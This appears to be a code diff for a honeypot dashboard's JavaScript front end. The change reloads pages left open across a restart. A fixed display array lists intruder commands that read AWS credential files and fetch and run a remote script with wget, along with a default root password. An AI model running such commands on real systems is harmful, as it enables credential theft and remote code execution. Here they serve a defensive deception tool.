@@ -68,9 +68,13 @@ function frame(page, ...body) {
 }
 // What an intruder types and what the operator gets for it. Fixed text.
 const SCENE = [["root / toor", "The login is accepted and recorded"], ["cat /root/.aws/credentials", "The keys are planted. Using them raises an alert"], ["wget http://203.0.113.9/x.sh; sh x.sh", "The file is stored for analysis and never runs"]];
+// A page left open across a restart may be older than the honeypot. Opening the new link in that tab changes
+// only the fragment, which does not load anything, so the page reloads itself. Returns true when it does.
+let run_ = null;
+const stale = run => { if (run && run_ && run !== run_) { dirty = false; location.reload(); return true; } run_ = run || run_; return false; };
 async function signIn(problem) {
   clearTimeout(timer); const my = ++gen; dirty = false;
-  const {method} = await api("login").catch(() => ({})); if (my !== gen) return;
+  const {method, run} = await api("login").catch(() => ({})); if (my !== gen || stale(run)) return;
   const pw = method === "password";
   const p = h("input", {id: "p", type: "password", autocomplete: "current-password"}), err = h("p", {class: "hot", role: "alert"}, problem || "");
   app.replaceChildren(h("div", {class: "auth"},
@@ -83,6 +87,7 @@ async function signIn(problem) {
 }
 // The link printed at startup is /#token=... A fragment is never sent to a server, and it is dropped from the address bar and history here.
 async function useLink() {
+  if (stale((await api("login").catch(() => ({}))).run)) return false;      // the reload picks the link up again
   const secret = location.hash.slice(7);
   history.replaceState(null, "", location.pathname + "#/overview"); at_ = location.hash;
   try { await api("login", "POST", {secret}); } catch (e) { signIn(e.message); return false; }
@@ -337,4 +342,4 @@ addEventListener("hashchange", () => {
   at_ = location.hash; scrollTo(0, 0); route();
 });
 addEventListener("beforeunload", e => { if (dirty) e.preventDefault(); });
-route();
+api("login").then(r => stale(r.run)).catch(() => {}).then(route);
